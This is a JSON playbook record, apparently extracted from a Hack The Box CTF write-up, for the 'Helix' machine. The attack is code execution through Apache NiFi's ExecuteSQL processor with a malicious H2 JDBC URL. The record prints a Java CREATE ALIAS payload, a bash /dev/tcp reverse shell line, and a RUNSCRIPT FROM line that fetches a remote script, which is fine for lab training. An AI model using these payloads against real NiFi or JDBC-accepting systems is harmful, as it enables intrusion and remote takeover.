@@ -1,0 +1,246 @@
+{
+  "id": "momenbasel-htb-writeups-helix-c80487e",
+  "technique_id": "TECH-ECFD516911C3B7BB",
+  "name": "Helix",
+  "category": "misc",
+  "schema_category": "miscellaneous",
+  "subcategory": "networking",
+  "platform": "Hack The Box",
+  "difficulty": "medium",
+  "os": "Linux",
+  "services": [
+    "http",
+    "https",
+    "ssh",
+    "dns"
+  ],
+  "technologies": [
+    "Java",
+    "Spring",
+    "Apache",
+    "nginx"
+  ],
+  "description": "Helix is built around an exposed Apache NiFi 1.21.0 instance (vhost flow.helix.htb:8080/nifi) modelling an industrial ICS/SCADA workflow. The attack abuses NiFi's ExecuteSQL processor by pointing it at a malicious H2 Database JDBC URL. H2's CREATE ALIAS feature allows registration of Java methods as SQL aliases - calling that alias executes arbitrary Java in the NiFi JVM, yielding shell as the NiFi service account. Root follows standard sudo / service misconfig review.",
+  "concept": "Helix is built around an exposed Apache NiFi 1.21.0 instance (vhost flow.helix.htb:8080/nifi) modelling an industrial ICS/SCADA workflow. The attack abuses NiFi's ExecuteSQL processor by pointing it at a malicious H2 Database JDBC URL. H2's CREATE ALIAS feature allows registration of Java methods as SQL aliases - calling that alias executes arbitrary Java in the NiFi JVM, yielding shell as the NiFi service account. Root follows standard sudo / service misconfig review.",
+  "objective": "Reproduce the documented solution for Helix and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Apache NiFi enumeration and processor abuse",
+    "ExecuteSQL processor as an RCE primitive",
+    "H2 Database CREATE ALIAS Java method execution",
+    "Controller service / processor creation with malicious JDBC URL",
+    "Vhost discovery via DNS / Host: header fuzzing"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [
+    "Any processor that accepts a JDBC URL is potentially a Java-alias RCE primitive (NiFi, ETL tools, BI dashboards). Always check H2 driver presence.",
+    "H2 INIT=, RUNSCRIPT FROM, and CREATE ALIAS form a famous attack triad - regularly weaponised against Spring Boot dev consoles and now NiFi processors.",
+    "ICS-themed boxes still tend to expose enterprise dataflow tools (NiFi, StreamSets, Apache Camel) on default vhost names like flow., ingest., pipeline..",
+    "Greybox: when reviewing a NiFi flow XML, every DBCPConnectionPool with a non-static JDBC URL is suspicious."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "momenbasel/htb-writeups",
+    "url": "https://github.com/momenbasel/htb-writeups/blob/a3a1efa73e3a935bc423941ac622fde48475b6c6/machines/medium/Helix/README.md",
+    "author": "momenbasel",
+    "license": "MIT",
+    "path": "machines/medium/Helix/README.md",
+    "commit": "a3a1efa73e3a935bc423941ac622fde48475b6c6",
+    "retrieved_at": "2026-11-23T21:43:43.494399+00:00",
+    "content_sha256": "8e5e28c9bdd4d4a8858bc98123b5c5f3578e0384955e22c40275ea0a107185ab",
+    "usage_note": "Derived methodology; source repository license: MIT.",
+    "external_writeups": [
+      "https://github.com/momenbasel/htb-writeups/blob/a3a1efa73e3a935bc423941ac622fde48475b6c6/machines/medium/Helix/README.md"
+    ],
+    "playbook_sha256": "7de32e0d19419b4cab0d9a994216caaa6063d0840325574455a211bb84fa105d",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/momenbasel/htb-writeups/blob/a3a1efa73e3a935bc423941ac622fde48475b6c6/machines/medium/Helix/README.md"
+    ],
+    "format": "markdown"
+  },
+  "source_urls": [
+    "https://github.com/momenbasel/htb-writeups/blob/a3a1efa73e3a935bc423941ac622fde48475b6c6/machines/medium/Helix/README.md"
+  ],
+  "source_repository": "momenbasel/htb-writeups",
+  "author": "momenbasel",
+  "license": "MIT",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-23T21:43:43.494465+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+  "when": {
+    "signals": [
+      "Helix",
+      "networking",
+      "Hack The Box"
+    ],
+    "services": [
+      "http",
+      "https",
+      "ssh",
+      "dns"
+    ],
+    "os": "Linux"
+  },
+  "steps": [
+    {
+      "id": "1-recon",
+      "phase": "recon",
+      "title": "1. Recon",
+      "action": "Add flow.helix.htb to /etc/hosts.",
+      "purpose": "",
+      "precondition": "",
+      "command": "nmap -p- --min-rate=10000 -sV -sC helix.htb\n# 22  ssh\n# 80  nginx\n# 8080  Apache NiFi (after vhost discovery)\n\n# vhost discovery\nffuf -u http://helix.htb -H \"Host: FUZZ.helix.htb\" -w subdomains.txt -mc 200\n# -> flow.helix.htb resolved to :8080",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "3. ExecuteSQL + H2 Java Alias RCE",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "3-executesql-h2-java-alias-rce",
+      "phase": "exploitation",
+      "title": "3. ExecuteSQL + H2 Java Alias RCE",
+      "action": "Create a DBCPConnectionPool controller service pointing at a malicious H2 in-memory DB: Drop an ExecuteSQL processor: Start the processor / flowfile. NiFi loads the H2 driver, CREATE ALIAS registers the Java method, the CALL triggers it - reverse shell as the nifi service user. Alternative payload (single-line): with init.sql:\n\nDocumented artifact:\nDatabase Connection URL:  jdbc:h2:mem:pwn;INIT=CREATE ALIAS PWN AS $$void pwn(String c) throws Exception { Runtime.getRuntime().exec(new String[]{\"bash\",\"-c\",c}); }$$\nDatabase Driver Class:    org.h2.Driver",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "3-executesql-h2-java-alias-rce-command-2",
+      "phase": "exploitation",
+      "title": "3. ExecuteSQL + H2 Java Alias RCE (command 2)",
+      "action": "Create a DBCPConnectionPool controller service pointing at a malicious H2 in-memory DB: Drop an ExecuteSQL processor: Start the processor / flowfile. NiFi loads the H2 driver, CREATE ALIAS registers the Java method, the CALL triggers it - reverse shell as the nifi service user. Alternative payload (single-line): with init.sql:\n\nDocumented artifact:\nCALL PWN('bash -c \"bash -i >& /dev/tcp/{target_ip}/4444 0>&1\"')",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "sql",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "3-executesql-h2-java-alias-rce-command-3",
+      "phase": "exploitation",
+      "title": "3. ExecuteSQL + H2 Java Alias RCE (command 3)",
+      "action": "Create a DBCPConnectionPool controller service pointing at a malicious H2 in-memory DB: Drop an ExecuteSQL processor: Start the processor / flowfile. NiFi loads the H2 driver, CREATE ALIAS registers the Java method, the CALL triggers it - reverse shell as the nifi service user. Alternative payload (single-line): with init.sql:\n\nDocumented artifact:\njdbc:h2:mem:test;INIT=RUNSCRIPT FROM 'http://{target_ip}/init.sql'",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "1-recon",
+      "phase": "recon",
+      "title": "1. Recon",
+      "action": "Add flow.helix.htb to /etc/hosts.",
+      "purpose": "",
+      "precondition": "",
+      "command": "nmap -p- --min-rate=10000 -sV -sC helix.htb\n# 22  ssh\n# 80  nginx\n# 8080  Apache NiFi (after vhost discovery)\n\n# vhost discovery\nffuf -u http://helix.htb -H \"Host: FUZZ.helix.htb\" -w subdomains.txt -mc 200\n# -> flow.helix.htb resolved to :8080",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "3. ExecuteSQL + H2 Java Alias RCE",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "3-executesql-h2-java-alias-rce",
+      "phase": "exploitation",
+      "title": "3. ExecuteSQL + H2 Java Alias RCE",
+      "action": "Create a DBCPConnectionPool controller service pointing at a malicious H2 in-memory DB: Drop an ExecuteSQL processor: Start the processor / flowfile. NiFi loads the H2 driver, CREATE ALIAS registers the Java method, the CALL triggers it - reverse shell as the nifi service user. Alternative payload (single-line): with init.sql:\n\nDocumented artifact:\nDatabase Connection URL:  jdbc:h2:mem:pwn;INIT=CREATE ALIAS PWN AS $$void pwn(String c) throws Exception { Runtime.getRuntime().exec(new String[]{\"bash\",\"-c\",c}); }$$\nDatabase Driver Class:    org.h2.Driver",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "3-executesql-h2-java-alias-rce-command-2",
+      "phase": "exploitation",
+      "title": "3. ExecuteSQL + H2 Java Alias RCE (command 2)",
+      "action": "Create a DBCPConnectionPool controller service pointing at a malicious H2 in-memory DB: Drop an ExecuteSQL processor: Start the processor / flowfile. NiFi loads the H2 driver, CREATE ALIAS registers the Java method, the CALL triggers it - reverse shell as the nifi service user. Alternative payload (single-line): with init.sql:\n\nDocumented artifact:\nCALL PWN('bash -c \"bash -i >& /dev/tcp/{target_ip}/4444 0>&1\"')",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "sql",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "3-executesql-h2-java-alias-rce-command-3",
+      "phase": "exploitation",
+      "title": "3. ExecuteSQL + H2 Java Alias RCE (command 3)",
+      "action": "Create a DBCPConnectionPool controller service pointing at a malicious H2 in-memory DB: Drop an ExecuteSQL processor: Start the processor / flowfile. NiFi loads the H2 driver, CREATE ALIAS registers the Java method, the CALL triggers it - reverse shell as the nifi service user. Alternative payload (single-line): with init.sql:\n\nDocumented artifact:\njdbc:h2:mem:test;INIT=RUNSCRIPT FROM 'http://{target_ip}/init.sql'",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "nmap",
+    "ffuf",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-23T21:43:43.497240+00:00",
+  "updated_at": "2026-11-26T16:35:35.710955+00:00"
+}
